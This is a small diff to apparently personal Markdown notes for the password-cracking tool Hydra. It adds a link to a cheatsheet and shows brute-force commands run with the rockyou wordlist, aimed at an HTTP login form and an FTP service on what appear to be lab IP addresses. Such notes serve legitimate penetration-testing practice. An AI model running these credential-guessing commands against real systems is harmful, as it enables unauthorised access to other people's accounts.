@@ -1,7 +1,10 @@
+## CheatSheet
+https://github.com/A1vinSmith/Hydra-Cheatsheet
+
 ### http-post-form
 `hydra -l molly -P /usr/share/wordlists/rockyou.txt 10.10.211.198 http-post-form "/login:username=^USER^&password=^PASS^:F=incorrect" -V`
 
-## ftp
+### ftp
 `hydra -t 4 -l dale -P /usr/share/wordlists/rockyou.txt -vV 10.10.10.6 ftp`
 `-t 4` 4 Number of parallel connections per target
 
